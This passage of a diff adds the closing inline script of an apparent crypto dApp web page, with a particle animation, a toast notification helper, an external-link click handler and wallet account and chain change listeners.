+                particle.style.animation = `float ${Math.random() * 20 + 10}s linear infinite`;
+                particle.style.opacity = Math.random() * 0.3;
+                particle.style.width = `${Math.random() * 3 + 1}px`;
+                particle.style.height = particle.style.width;
+                container.appendChild(particle);
+            }
+        }
+
+        function showToast(message, type = 'success') {
+            const toast = document.getElementById("toast");
+            const toastText = document.getElementById("toast-text");
+            
+            toastText.textContent = message;
+            
+            if (type === 'error') {
+                toast.style.background = '#dc2626';
+            } else if (type === 'warning') {
+                toast.style.background = '#f59e0b';
+            } else {
+                toast.style.background = '#2D7EE9';
+            }
+            
+            toast.style.transform = 'translateY(0)';
+            
+            setTimeout(() => {
+                toast.style.transform = 'translateY(200%)';
+            }, 3000);
+        }
+
+        // Fix for dApp browsers - ensure URLs work properly
+        document.addEventListener('click', function(e) {
+            const target = e.target.closest('a');
+            if (target && target.getAttribute('href') && !target.getAttribute('href').startsWith('#')) {
+                e.preventDefault();
+                const url = target.getAttribute('href');
+                if (url && url.startsWith('http')) {
+                    window.open(url, '_blank');
+                }
+            }
+        });
+
+        // Listen for account changes
+        if (typeof window.ethereum !== 'undefined') {
+            window.ethereum.on('accountsChanged', function(accounts) {
+                if (accounts.length > 0) {
+                    userAccount = accounts[0];
+                    showConnectedState(userAccount);
+                } else {
+                    userAccount = null;
+                    showNotConnectedState();
+                }
+            });
+
+            window.ethereum.on('chainChanged', function() {
+                window.location.reload();
+            });
+        }
+    </script>
+</body>
+</html>
